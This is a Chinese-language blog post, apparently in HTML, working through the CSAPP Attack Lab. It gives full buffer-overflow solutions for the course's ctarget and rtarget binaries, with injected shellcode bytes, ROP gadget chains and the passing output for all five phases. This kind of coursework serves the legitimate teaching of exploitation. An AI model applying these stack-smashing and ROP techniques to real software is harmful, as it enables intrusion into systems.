@@ -1,0 +1,162 @@
+<!DOCTYPE html> <html lang="en"> <head> <meta http-equiv="Content-Type" content="text/html; charset=UTF-8"> <meta charset="utf-8"> <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no"> <meta http-equiv="X-UA-Compatible" content="IE=edge"> <title> CSAPP深入理解计算机系统 Lab3(attack Lab) 详解 | Jingzhou Zhang' Blog </title> <meta name="author" content="Jingzhou Zhang"> <meta name="description" content="A simple, whitespace theme for academics. Based on [*folio](https://github.com/bogoli/-folio) design. "> <meta name="keywords" content="jekyll, jekyll-theme, academic-website, portfolio-website"> <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https:; style-src 'self' 'unsafe-inline' https:; img-src 'self' data: https:; font-src 'self' data: https:; media-src 'self' https:; frame-src 'self' https:; connect-src 'self' https:;"> <link rel="stylesheet" href="/assets/css/bootstrap.min.css?v=a4b3f509e79c54a512b890d73235ef04"> <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/mdbootstrap@4.20.0/css/mdb.min.css" integrity="sha256-jpjYvU3G3N6nrrBwXJoVEYI/0zw8htfFnhT9ljN3JJw=" crossorigin="anonymous"> <link defer rel="stylesheet" href="/assets/css/academicons.min.css?v=f0b7046b84e425c55f3463ac249818f5"> <link defer rel="stylesheet" href="/assets/css/scholar-icons.css?v=62b2ac103a88034e6882a5be5f3e2772"> <link rel="preconnect" href="https://fonts.googleapis.com"> <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin> <link defer rel="stylesheet" type="text/css" href="https://fonts.googleapis.com/css2?family=Noto+Serif:ital,wght@0,100..900;1,100..900&amp;display=swap"> <link defer rel="stylesheet" href="/assets/css/jekyll-pygments-themes-github.css?v=591dab5a4e56573bf4ef7fd332894c99" media="" id="highlight_theme_light"> <link rel="shortcut icon" href="data:image/svg+xml,&lt;svg%20xmlns=%22http://www.w3.org/2000/svg%22%20viewBox=%220%200%20100%20100%22&gt;&lt;text%20y=%22.9em%22%20font-size=%2290%22&gt;%E2%9A%9B%EF%B8%8F&lt;/text&gt;&lt;/svg&gt;"> <link rel="stylesheet" href="/assets/css/main.css?v=d41d8cd98f00b204e9800998ecf8427e"> <link rel="canonical" href="https://lcjd99.github.io/blog/2023/csapp-lab3/"> <script src="/assets/js/theme.js?v=5fea5159b787642c1bbc1f334d60f883"></script> <link defer rel="stylesheet" href="/assets/css/jekyll-pygments-themes-native.css?v=5847e5ed4a4568527aa6cfab446049ca" media="none" id="highlight_theme_dark"> <script>
+    initTheme();
+  </script> </head> <body class="fixed-top-nav "> <header> <nav id="navbar" class="navbar navbar-light navbar-expand-sm fixed-top" role="navigation"> <div class="container"> <a class="navbar-brand title font-weight-lighter" href="/"> Jingzhou Zhang' Blog </a> <button class="navbar-toggler collapsed ml-auto" type="button" data-toggle="collapse" data-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation"> <span class="sr-only">Toggle navigation</span> <span class="icon-bar top-bar"></span> <span class="icon-bar middle-bar"></span> <span class="icon-bar bottom-bar"></span> </button> <div class="collapse navbar-collapse text-right" id="navbarNav"> <ul class="navbar-nav ml-auto flex-nowrap"> <li class="nav-item "> <a class="nav-link" href="/">about </a> </li> <li class="nav-item active"> <a class="nav-link" href="/blog/">blog </a> </li> <li class="nav-item"> <button id="search-toggle" title="Search" onclick="openSearchModal()"> <span class="nav-link">ctrl k <i class="fa-solid fa-magnifying-glass"></i></span> </button> </li> <li class="toggle-container"> <button id="light-toggle" title="Change theme"> <i class="fa-half-sun-moon" id="light-toggle-system"></i> <i class="fa-solid fa-moon" id="light-toggle-dark"></i> <i class="fa-solid fa-sun" id="light-toggle-light"></i> </button> </li> </ul> </div> </div> </nav> <progress id="progress" value="0"> <div class="progress-container"> <span class="progress-bar"></span> </div> </progress> </header> <div class="container mt-5" role="main"> <div class="post"> <header class="post-header"> <h1 class="post-title">CSAPP深入理解计算机系统 Lab3(attack Lab) 详解</h1> <p class="post-meta"> Created on October 21, 2023 </p> <p class="post-tags"> <a href="/blog/2023"> <i class="fa-solid fa-calendar fa-sm"></i> 2023 </a>   ·   <a href="/blog/tag/c"> <i class="fa-solid fa-hashtag fa-sm"></i> C</a>   ·   <a href="/blog/category/csapp"> <i class="fa-solid fa-tag fa-sm"></i> CSAPP</a> </p> </header> <article class="post-content"> <div id="markdown-content"> <blockquote> <p>本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。</p> </blockquote> <h2 id="实验说明">实验说明</h2> <p>本实验通过向两个程序中进行攻击已达到攻击目的，通过这个实验能了解到通过缓冲区溢出的方法攻击程序的方法，同时对汇编代码、<code class="language-plaintext highlighter-rouge">GDB</code>和<code class="language-plaintext highlighter-rouge">OBJDUMP</code>等工具以及代码在机器中执行的过程的理解有更深的理解。</p> <p>在动手实验之前需要仔细阅读<a href="http://csapp.cs.cmu.edu/3e/attacklab.pdf" rel="external nofollow noopener" target="_blank">实验说明</a>, 本实验可以在实验说明的引导下顺利完成。</p> <p>实验中主要包括两个可执行程序<code class="language-plaintext highlighter-rouge">ctarget</code>和<code class="language-plaintext highlighter-rouge">rtarget</code>，两个可执行程序都会从标准输入中读入一个字符串在缓冲区中，但是并不会检测是否会出现缓冲区溢出。但是程序会在反馈信息中表示是否出现缓冲区溢出。同时还有一个工具<code class="language-plaintext highlighter-rouge">HEX2RAW</code>，是为了方便我们将二进制代码(16进制表示方式)变成对应的ascii码串作为可执行程序的输入</p> <p>其中有一些需要说明的重点：</p> <ul> <li>在企图植入的代码中不应该包含<code class="language-plaintext highlighter-rouge">0x0a</code>，因为这在ascii中代表换行符，而实验中是按行读取</li> <li> <code class="language-plaintext highlighter-rouge">HEX2RAW</code> 要按照小端序的方式写入，并且都要补齐两位。</li> </ul> <h3 id="一点小坑">一点小坑</h3> <p>出现报错</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>FAILED: Initialization error: Running on an illegal host
+</code></pre></div></div> <p>由于我们无法连接到CMU的服务器，所以通常的执行方法会导致程序卡在等待服务器响应上，因此每次执行都需要带上<code class="language-plaintext highlighter-rouge">-q</code>的参数离线执行。</p> <h2 id="实验具体流程">实验具体流程</h2> <h3 id="part1-level1-phase-1">Part1 Level1 (Phase 1)</h3> <p>这是一个热身实验，目标是让程序执行到一个目标位置的函数<code class="language-plaintext highlighter-rouge">touch1</code>。对于本题的思路如下：</p> <p>首先我们需要知道<code class="language-plaintext highlighter-rouge">touch1</code>的的地址便于我们写入栈中，可以通过<code class="language-plaintext highlighter-rouge">objdump -d &gt; source.S</code>的方式找到其位置(文本编辑器的查找),查找到如下</p> <pre><code class="language-asm">00000000004017c0 g     F .text  000000000000002c  touch1
+</code></pre> <p>说明touch1的位置在<code class="language-plaintext highlighter-rouge">0x4017c0</code>的位置。我们的目标就是将这个地址放在栈记录函数返回值的地方，并在函数<code class="language-plaintext highlighter-rouge">getbuf</code>调用<code class="language-plaintext highlighter-rouge">ret</code>时进入这个部分代码。</p> <p>然后我们需要知道<code class="language-plaintext highlighter-rouge">buffer</code>的大小，这里需要查看<code class="language-plaintext highlighter-rouge">getbuf</code>的代码，在Lab2中我主要通过阅读<code class="language-plaintext highlighter-rouge">objdump -t</code>的逆向汇编解题，这次我主要通过<code class="language-plaintext highlighter-rouge">gdb</code>来完成。我们执行<code class="language-plaintext highlighter-rouge">gdb ctarget</code>并直接<code class="language-plaintext highlighter-rouge">b getbuf</code>设置断点,然后<code class="language-plaintext highlighter-rouge">r -q</code>执行到断点位置。接着执行汇编如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> disas
+Dump of assembler code <span class="k">for function </span>getbuf:
+<span class="o">=&gt;</span> 0x00000000004017a8 &lt;+0&gt;:	sub    <span class="nv">$0x28</span>,%rsp
+   0x00000000004017ac &lt;+4&gt;:	mov    %rsp,%rdi
+   0x00000000004017af &lt;+7&gt;:	call   0x401a40 &lt;Gets&gt;
+   0x00000000004017b4 &lt;+12&gt;:	mov    <span class="nv">$0x1</span>,%eax
+   0x00000000004017b9 &lt;+17&gt;:	add    <span class="nv">$0x28</span>,%rsp
+   0x00000000004017bd &lt;+21&gt;:	ret
+End of assembler dump.
+</code></pre></div></div> <p>在这里能看到实际上分配的空间为<code class="language-plaintext highlighter-rouge">0x28B</code>。并且不会做缓冲区溢出的验证，我们可以先任意填充数据将缓存区填满，并在继续填写将返回值修改为<code class="language-plaintext highlighter-rouge">0x00000000004017c0</code>。但是需要注意的是小端序的存储方式，我们可以将数据以16进制的格式写入一个文本文件，便于 <code class="language-plaintext highlighter-rouge">HEX2RAW</code> 转换为我们需要的数据。我填写的数据在<code class="language-plaintext highlighter-rouge">key_1.txt</code></p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+c0 17 40 00 00 00 00 00
+</code></pre></div></div> <p>使用如下命令</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_1.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch1!: You called touch1<span class="o">()</span>
+Valid solution <span class="k">for </span>level 1 with target ctarget
+PASS: Would have posted the following:
+	user <span class="nb">id	</span>bovik
+	course	15213-f15
+	lab	attacklab
+	result	1:PASS:0xffffffff:ctarget:1
+</code></pre></div></div> <h3 id="part1-level2-phase-2">Part1 Level2 (Phase 2)</h3> <p>这个部分的可以看到汇编代码中有如下部分</p> <pre><code class="language-asm">   0x00000000004017fc &lt;+16&gt;:    cmp    0x202ce2(%rip),%edi  # 0x6044e4 &lt;cookie&gt;
+</code></pre> <p>直接给出了所需要比较的值<code class="language-plaintext highlighter-rouge">cookie</code>的位置，直接用gdb打印出结果</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> x/x 0x6044e4
+0x6044e4 &lt;cookie&gt;:      0x59b997fa
+</code></pre></div></div> <p>现在的目标就变成如何将这个值写入到寄存器<code class="language-plaintext highlighter-rouge">rdi</code>中，根据提示信息我们不要使用除<code class="language-plaintext highlighter-rouge">ret</code>以外的其他跳转指令，所以就要借助栈即存储地址又存储指令。我们可以将将示意图表示如下</p> <p><img src="https://pic4.zhimg.com/80/v2-217ebf4b5c8832f3762d154634397080.png" alt="Image"></p> <p>因为我们只能通过输入字符串的方式去攻击，所以我们能做的就是将函数返回地址改为栈中下一行的地址(这里的索引为示例，实际情况中栈的地址是向下增长的)，并将下一行作为注入函数的代码段，同时记得再将返回地址利用<code class="language-plaintext highlighter-rouge">mov</code>写入栈中，并将<code class="language-plaintext highlighter-rouge">rsp</code>寄存器移动到相应地方以利用<code class="language-plaintext highlighter-rouge">ret</code>进入<code class="language-plaintext highlighter-rouge">touch2</code>。</p> <p>我的注入代码段如下：</p> <pre><code class="language-asm">mov $0x59b997fa, %rdi
+add $0x4, %rsp " 通过后续代码长度计算需要加的长度,0x4是标记一下位置，方便找
+ret
+</code></pre> <p>将上述代码保存在<code class="language-plaintext highlighter-rouge">a.S</code>中，并执行 用于生成二进制代码</p> <pre><code class="language-asm">0000000000000000 &lt;.text&gt;:
+   0:   48 c7 c7 fa 97 b9 59    mov    $0x59b997fa,%rdi
+   7:   48 83 c4 04             add    $0x4,%rsp
+   b:   c3                      ret
+</code></pre> <p>这段代码中我们能看出我们需要将<code class="language-plaintext highlighter-rouge">rsp</code>移动<code class="language-plaintext highlighter-rouge">b + 1</code>也就是<code class="language-plaintext highlighter-rouge">c</code>，寻找<code class="language-plaintext highlighter-rouge">touch2</code>函数的地址方式见上一题，最终注入为</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+a8 dc 61 55 00 00 00 00   //下一行的地址
+48 c7 c7 fa 97 b9 59
+48 83 c4 0c
+c3
+ec 17 40 00 00 00 00 00
+</code></pre></div></div> <p>执行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_2.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch2!: You called touch2<span class="o">(</span>0x59b997fa<span class="o">)</span>
+Valid solution <span class="k">for </span>level 2 with target ctarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:ctarget:2
+</code></pre></div></div> <h3 id="part1-level3-phase-3">Part1 Level3 (Phase 3)</h3> <p>本题和上一题的区别不大，仅仅是改为注入一个字符串指针作为参数，我们可以将字符串的值存在栈中，而将参数传回，具体操作过程如下</p> <p><img src="https://pic4.zhimg.com/80/v2-6975107c9128a0bdfaa89c47fef8c7db.png" alt="Image"></p> <p>注入的代码段和上一题格式相同，需要修改的参数是<code class="language-plaintext highlighter-rouge">rdi</code>的值应该为上图栈中第5行的部分。</p> <p>首先我们需要知道字符串的值如下，这里我们直接利用<code class="language-plaintext highlighter-rouge">gdb</code>，我们先像第一个题一样直接将返回地址设置为<code class="language-plaintext highlighter-rouge">touch3</code>，并在<code class="language-plaintext highlighter-rouge">touch3</code>处设置断点开始执行，并单步调试到<code class="language-plaintext highlighter-rouge">mov 0x202bd3(%rip),%edi</code>后直接通过<code class="language-plaintext highlighter-rouge">p/x $edi</code>打印出其值为<code class="language-plaintext highlighter-rouge">0x59b997fa</code>，我们知道<code class="language-plaintext highlighter-rouge">$rdi</code>和<code class="language-plaintext highlighter-rouge">$rsi</code>作为参数传递给函数<code class="language-plaintext highlighter-rouge">hexmatch</code>中，通过<code class="language-plaintext highlighter-rouge">disas hexmatch</code>可以发现，该函数实际上通过<code class="language-plaintext highlighter-rouge">__sprintf_chk</code>这个库函数将<code class="language-plaintext highlighter-rouge">$edi</code>的值格式化为字符串，具体格式为<code class="language-plaintext highlighter-rouge">"%.8x"</code>表示以16进制方式转换，也就是是说转换后的字符串为<code class="language-plaintext highlighter-rouge">"59b997fa"</code>，说明我们需要在上图6的位置添入的就是这个字符串，字符串序列为<code class="language-plaintext highlighter-rouge">35 39 62 39 39 37 66 61 00</code>注意字符串末尾的 <code class="language-plaintext highlighter-rouge">00</code></p> <p>编写汇编如下：</p> <pre><code class="language-asm">mov $0x22222222, %rsp
+mov $0x22222222, %rdi
+ret
+</code></pre> <p>其中的数后续根据具体地址修改</p> <p>编译并反汇编后得到如下</p> <pre><code class="language-asm">Disassembly of section .text:
+
+0000000000000000 &lt;.text&gt;:
+   0:   48 c7 c4 22 22 22 22    mov    $0x22222222,%rsp
+   7:   48 c7 c7 22 22 22 22    mov    $0x22222222,%rdi
+   e:   c3                      ret
+</code></pre> <p>我们可以根据上述地址加以修改，<code class="language-plaintext highlighter-rouge">gdb</code>中断点在<code class="language-plaintext highlighter-rouge">getbuf</code>处查看栈指针位置为</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">(</span>gdb<span class="o">)</span> print <span class="nv">$rsp</span>
+<span class="nv">$3</span> <span class="o">=</span> <span class="o">(</span>void <span class="k">*</span><span class="o">)</span> 0x5561dca0
+</code></pre></div></div> <p>说明写入的位置在 <code class="language-plaintext highlighter-rouge">0x5561dca0 + 0x8 + 0xe = 0x5561dcb7</code> 和 <code class="language-plaintext highlighter-rouge">0x5561dcb7 + 0x8 = 0x5561dcbf</code>，这样就可以得出最终的代码二进制代码如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+a8 dc 61 55 00 00 00 00
+48 c7 c4 b7 dc 61 55
+48 c7 c7 bf dc 61 55
+c3
+fa 18 40 00 00 00 00 00 //touch3
+35 39 62 39 39 37 66 61 00 //string
+</code></pre></div></div> <p>运行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_3.txt | ./ctarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch3!: You called touch3<span class="o">(</span><span class="s2">"59b997fa"</span><span class="o">)</span>
+Valid solution <span class="k">for </span>level 3 with target ctarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:ctarget:3
+</code></pre></div></div> <h3 id="part2-level2-phase-4">Part2 Level2 (Phase 4)</h3> <p>在第二部分中程序进行了增强，具体如下：</p> <ol> <li>栈的地址进行了随机化，意味着无法再直接确定攻击的地址</li> <li>内存中为栈分配的空间没有了执行权限，意味着无法注入代码段在栈中</li> </ol> <p>但是我们“小工具“可以通过其原有代码的部分代码段作为我们执行的二进制代码，从而产生我们需要的效果。<strong>这里的小工具实际上是一个函数的最后部分，执行这个片断的代码并返回栈中，继续<code class="language-plaintext highlighter-rouge">ret</code>到栈中下一行所指向的代码,由于在此其间并没有call过这个函数，栈中的数据并不会被破坏修改，从而能按照栈中的地址一步步执行</strong>。</p> <p>在这个部分我们需要在这个限制条件下重新入侵到<code class="language-plaintext highlighter-rouge">Phase 2</code>函数中，并给予限制如下：</p> <ol> <li>解决方案需要使用小工具的方式实现</li> <li>只能使用到前八个寄存器</li> <li>限制使用的指令为<code class="language-plaintext highlighter-rouge">movq popq ret nop</code> </li> </ol> <p>实际上看上去是一些限制其实也是一些提示，帮助我们减少检索指令的范围。同时所有可能用到的指令都作为附件放在文档的最后，大家做的时候应该仔细查阅。</p> <p><strong>接下来开始实验的过程</strong></p> <p>首先将汇编代码保存本地</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>objdump <span class="nt">-d</span> rtarget <span class="o">&gt;</span> rtarget.S
+</code></pre></div></div> <p>按照要求找到<code class="language-plaintext highlighter-rouge">start_farm</code> 和 <code class="language-plaintext highlighter-rouge">mid_farm</code>之间的汇编代码。根据需求，我们需要修改<code class="language-plaintext highlighter-rouge">%rdi</code>寄存器的值，并将执行的<code class="language-plaintext highlighter-rouge">PC</code>跳转到<code class="language-plaintext highlighter-rouge">touch2</code>函数的位置。首先查看cookie的值（方法同<code class="language-plaintext highlighter-rouge">Phase 2</code>）为<code class="language-plaintext highlighter-rouge">0x59b997fa</code> 。现在需要将这个值放入栈中并在小工具中将<code class="language-plaintext highlighter-rouge">popq</code>到某个寄存器中，在执行寄存器<code class="language-plaintext highlighter-rouge">movq</code>指令即可。</p> <p>观察工具代码部分有如下代码</p> <pre><code class="language-asm">00000000004019a7 &lt;addval_219&gt;:
+  4019a7:	8d 87 51 73 58 90    	lea    -0x6fa78caf(%rdi),%eax
+  4019ad:	c3                   	ret
+</code></pre> <p>这里最后的<code class="language-plaintext highlighter-rouge">58 90 c3</code> 分别对应三个指令<code class="language-plaintext highlighter-rouge">popq %rax</code> 、<code class="language-plaintext highlighter-rouge">nop</code> 、<code class="language-plaintext highlighter-rouge">ret</code>，所以我们可以在栈中存放同上面的值<code class="language-plaintext highlighter-rouge">0x59b997fa</code> 将其移动到<code class="language-plaintext highlighter-rouge">%rax</code>中。</p> <p>接下来我们抱着目的性的找<code class="language-plaintext highlighter-rouge">movq %rax %rdi</code> , 也就是<code class="language-plaintext highlighter-rouge">48 89 c7</code>观察以下函数满足规则发现</p> <pre><code class="language-asm">00000000004019c3 &lt;setval_426&gt;:
+  4019c3:	c7 07 48 89 c7 90    	movl   $0x90c78948,(%rdi)
+  4019c9:	c3                   	ret
+</code></pre> <p>因此这个栈中的代码放置应该如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>1: 0x00000000004019ab   //addr &lt;addval_219&gt; + 4
+2: 0x0000000059b997fa		//需要的值用于popq
+3: 0x00000000004019c5 	//addr &lt;setval_426&gt; + 2
+4: 0x00000000004017ec 	//addr &lt;touch2&gt;
+</code></pre></div></div> <p>转换为二进制代码如下</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+ab 19 40 00 00 00 00 00
+fa 97 b9 59 00 00 00 00
+c5 19 40 00 00 00 00 00
+ec 17 40 00 00 00 00 00
+</code></pre></div></div> <p>最终执行结果如下</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_4.txt | ./rtarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch2!: You called touch2<span class="o">(</span>0x59b997fa<span class="o">)</span>
+Valid solution <span class="k">for </span>level 2 with target rtarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:rtarget:2
+</code></pre></div></div> <h3 id="part2-level3-phase-5">Part2 Level3 (Phase 5)</h3> <p>这个部分就完全如法炮制的执行到<code class="language-plaintext highlighter-rouge">Phase 3</code>即可。通过上一题知道，其实执行到<code class="language-plaintext highlighter-rouge">touch</code>部分应该是和<code class="language-plaintext highlighter-rouge">ctarget</code>共用的代码段，所以可以直接认为需要的字符串参数为<code class="language-plaintext highlighter-rouge">0x59b997fa</code>即可。</p> <p>但是当栈的位置不可知时只能利用<code class="language-plaintext highlighter-rouge">%rsp</code>指针的相对值，意味着我们需要计算出偏移量，对于这道题中如何加偏移量是重点。文档中其实没有给出任何执行运算的二进制代码，因此我们需要自己找。通过查找发现并没有<code class="language-plaintext highlighter-rouge">add</code>指令的操作码<code class="language-plaintext highlighter-rouge">83</code>，但是有<code class="language-plaintext highlighter-rouge">lea</code> 的函数如下</p> <pre><code class="language-asm">00000000004019d6 &lt;add_xy&gt;:
+  4019d6:	48 8d 04 37          	lea    (%rdi,%rsi,1),%rax
+  4019da:	c3                   	ret
+</code></pre> <p>所以根据提供的函数，我们可以大致写出以下思路</p> <pre><code class="language-asm">popq %rax
+(偏移量)
+movl %eax, %edx
+movl %edx, %ecx
+movl %ecx, %esi
+movq %rsp, %rax
+movq %rax, %rdi
+lea (%rdi, %rsi, 1), %rax
+movq %rax, %rdi
+touch3
+string
+</code></pre> <p>偏移量为取出<code class="language-plaintext highlighter-rouge">%rsp</code>的值到<code class="language-plaintext highlighter-rouge">string</code>的距离，为<code class="language-plaintext highlighter-rouge">8 * 4 = 32B</code> 也就是<code class="language-plaintext highlighter-rouge">0x20</code></p> <p>如上图的思路可以转换为二进制代码如下：</p> <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+ab 19 40 00 00 00 00 00
+20 00 00 00 00 00 00 00
+
+dd 19 40 00 00 00 00 00 /* movl %eax, %edx */
+69 1a 40 00 00 00 00 00 /* movl %edx, %ecx */
+27 1a 40 00 00 00 00 00 /* movl %ecx, %esi */
+06 1a 40 00 00 00 00 00 /* movq %rsp, %rax */
+c5 19 40 00 00 00 00 00 /* movq %rax, %rdi  */
+d6 19 40 00 00 00 00 00 /* lea (%rdi, %rsi, 1), %rax */
+c5 19 40 00 00 00 00 00 /* movq %rax, %rdi */
+fa 18 40 00 00 00 00 00 /* touch3 */
+35 39 62 39 39 37 66 61 00 /* string */
+
+</code></pre></div></div> <p>最后运行结果如下：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nv">$ </span>./hex2raw <span class="nt">-i</span> key_5.txt | ./rtarget <span class="nt">-q</span>
+Cookie: 0x59b997fa
+Type string:Touch3!: You called touch3<span class="o">(</span><span class="s2">"59b997fa"</span><span class="o">)</span>
+Valid solution <span class="k">for </span>level 3 with target rtarget
+PASS: Would have posted the following:
+        user <span class="nb">id </span>bovik
+        course  15213-f15
+        lab     attacklab
+        result  1:PASS:0xffffffff:rtarget:3
+</code></pre></div></div> <h2 id="总结">总结</h2> <p>这个实验总体来说难度不大，但是很有趣味性，通过对栈溢出的攻击，让我们明白程序检测栈是否溢出的重要性。（不过到最后一题才看到<code class="language-plaintext highlighter-rouge">hex2raw</code>支持注释，对实验的便捷性还是提供一定帮助。）</p> </div> </article> <br> <hr> <br> <ul class="list-disc pl-8"></ul> <h2 class="text-3xl font-semibold mb-4 mt-12">Enjoy Reading This Article?</h2> <p class="mb-2">Here are some more articles you might like to read next:</p> <li class="my-2"> <a class="text-pink-700 underline font-semibold hover:text-pink-800" href="/blog/2026/computer-use-agent-kv-cache/">Computer Use Agent KV Cache 算法视角的优化方法</a> </li> <li class="my-2"> <a class="text-pink-700 underline font-semibold hover:text-pink-800" href="/blog/2024/docker-basics/">docker 入门教程（一）：基本用法</a> </li> <li class="my-2"> <a class="text-pink-700 underline font-semibold hover:text-pink-800" href="/blog/2024/git-basics/">git 入门教程（一）：基本用法</a> </li> <li class="my-2"> <a class="text-pink-700 underline font-semibold hover:text-pink-800" href="/blog/2024/c-format-output/">C语言格式化输出问题</a> </li> <li class="my-2"> <a class="text-pink-700 underline font-semibold hover:text-pink-800" href="/blog/2024/c-memory-management/">重新学习C语言内存管理</a> </li> </div> </div> <footer class="fixed-bottom" role="contentinfo"> <div class="container mt-0"> © Copyright 2026 Jingzhou Zhang. Powered by <a href="https://jekyllrb.com/" target="_blank" rel="external nofollow noopener">Jekyll</a> with <a href="https://github.com/alshedivat/al-folio" rel="external nofollow noopener" target="_blank">al-folio</a> theme. Hosted by <a href="https://pages.github.com/" target="_blank" rel="external nofollow noopener">GitHub Pages</a>. Photos from <a href="https://unsplash.com" target="_blank" rel="external nofollow noopener">Unsplash</a>. </div> </footer> <script src="https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js" integrity="sha256-/xUj+3OJU5yExlq6GSYGSHk7tPXikynS7ogEvDej/m4=" crossorigin="anonymous"></script> <script src="/assets/js/bootstrap.bundle.min.js"></script> <script src="https://cdn.jsdelivr.net/npm/mdbootstrap@4.20.0/js/mdb.min.js" integrity="sha256-NdbiivsvWt7VYCt6hYNT3h/th9vSTL4EDWeGs5SN3DA=" crossorigin="anonymous"></script> <script defer src="https://cdn.jsdelivr.net/npm/masonry-layout@4.2.2/dist/masonry.pkgd.min.js" integrity="sha256-Nn1q/fx0H7SNLZMQ5Hw5JLaTRZp0yILA/FRexe19VdI=" crossorigin="anonymous"></script> <script defer src="https://cdn.jsdelivr.net/npm/imagesloaded@5.0.0/imagesloaded.pkgd.min.js" integrity="sha256-htrLFfZJ6v5udOG+3kNLINIKh2gvoKqwEhHYfTTMICc=" crossorigin="anonymous"></script> <script defer src="/assets/js/masonry.js?v=a0db7e5d5c70cc3252b3138b0c91dcaf" type="text/javascript"></script> <script defer src="https://cdn.jsdelivr.net/npm/medium-zoom@1.1.0/dist/medium-zoom.min.js" integrity="sha256-ZgMyDAIYDYGxbcpJcfUnYwNevG/xi9OHKaR/8GK+jWc=" crossorigin="anonymous"></script> <script defer src="/assets/js/zoom.js?v=85ddb88934d28b74e78031fd54cf8308"></script> <script src="/assets/js/no_defer.js?v=2781658a0a2b13ed609542042a859126"></script> <script defer src="/assets/js/common.js?v=c15de51d4bb57887caa2c21988d97279"></script> <script defer src="/assets/js/copy_code.js?v=c8a01c11a92744d44b093fc3bda915df" type="text/javascript"></script> <script defer src="/assets/js/jupyter_new_tab.js?v=d9f17b6adc2311cbabd747f4538bb15f"></script> <script async src="https://d1bxh8uas1mnw7.cloudfront.net/assets/embed.js"></script> <script async src="https://badge.dimensions.ai/badge.js"></script> <script defer type="text/javascript" id="MathJax-script" src="https://cdn.jsdelivr.net/npm/mathjax@3.2.2/es5/tex-mml-chtml.js" integrity="sha256-MASABpB4tYktI2Oitl4t+78w/lyA+D7b/s9GEP0JOGI=" crossorigin="anonymous"></script> <script src="/assets/js/mathjax-setup.js?v=a5bb4e6a542c546dd929b24b8b236dfd"></script> <script defer src="https://cdnjs.cloudflare.com/polyfill/v3/polyfill.min.js?features=es6" crossorigin="anonymous"></script> <script defer src="/assets/js/progress-bar.js?v=2f30e0e6801ea8f5036fa66e1ab0a71a" type="text/javascript"></script> <script src="/assets/js/vanilla-back-to-top.min.js?v=f40d453793ff4f64e238e420181a1d17"></script> <script>
+    addBackToTop();
+  </script> <script type="module" src="/assets/js/search/ninja-keys.min.js?v=a3446f084dcaecc5f75aa1757d087dcf"></script> <ninja-keys hidebreadcrumbs noautoloadmdicons placeholder="Type to start searching"></ninja-keys> <script src="/assets/js/search-setup.js?v=6c304f7b1992d4b60f7a07956e52f04a"></script> <script src="/assets/js/search-data.js"></script> <script src="/assets/js/shortcut-key.js?v=ccc841c459bfc0e64c1c2b5acd10df02"></script> </body> </html>
